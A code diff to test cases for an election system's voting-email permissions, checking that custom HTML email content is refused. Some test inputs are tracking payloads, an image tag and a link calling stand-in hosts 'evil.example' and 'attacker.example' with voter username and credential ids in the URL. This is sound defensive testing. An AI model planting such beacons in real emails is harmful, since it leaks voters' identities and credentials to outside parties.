@@ -355,7 +355,7 @@ class ElectionEditEmailPermissionTests(TestCase):
 
     def test_election_committee_cannot_write_custom_voting_email_content(self) -> None:
         resp = self._save_new_draft(
-            subject="Vote", html_content='<img src="https://evil.example/?c={{ credential_id }}">', text_content="Vote"
+            subject="Vote", html_content="<p>Custom {{ credential_public_id }}</p>", text_content="Vote"
         )
 
         self.assertEqual(resp.status_code, 403)
@@ -379,6 +379,20 @@ class ElectionEditEmailPermissionTests(TestCase):
 
                 self.assertEqual(resp.status_code, 400)
                 self.assertIn("Template error", " ".join(resp.json()["errors"]["__all__"]))
+        self.assertFalse(Election.objects.exists())
+
+    def test_snapshot_that_could_report_who_opened_the_email_is_rejected_at_save(self) -> None:
+        grant_permission("elector", ASTRA_CHANGE_SYSTEM_EMAIL_TEMPLATE)
+
+        for html_content in (
+            '<img src="https://attacker.example/?u={{ username }}">',
+            '<a href="https://attacker.example/?c={{ credential_public_id }}">vote</a>',
+        ):
+            with self.subTest(html_content=html_content):
+                resp = self._save_new_draft(subject="Vote", html_content=html_content, text_content="Vote")
+
+                self.assertEqual(resp.status_code, 400)
+                self.assertIn("could report", " ".join(resp.json()["errors"]["__all__"]))
         self.assertFalse(Election.objects.exists())
 
     def test_system_template_permission_lets_the_committee_write_custom_content(self) -> None:
